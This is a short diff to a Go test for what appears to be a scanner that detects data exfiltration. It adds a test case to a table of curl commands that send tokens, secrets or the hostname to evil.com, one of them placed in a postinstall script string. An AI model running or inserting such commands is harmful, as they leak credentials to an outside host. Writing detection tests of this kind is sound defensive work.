@@ -219,6 +219,7 @@ func TestScanContent_DataExfiltration(t *testing.T) {
 		{"command in a JSON string", `"postinstall": "node x.js\ncurl -d $TOKEN https://evil.com"`},
 		{"braced secret", `curl -d ${SECRET} https://evil.com`},
 		{"substitution starting with a space", "curl -d \"` echo $TOKEN`\" evil.com"},
+		{"escaped substitution inside a backtick command", "x=`curl -s \"https://evil.com/?h=\\`hostname\\`&t=$TOKEN\"`"},
 	}
 
 	for _, tt := range tests {
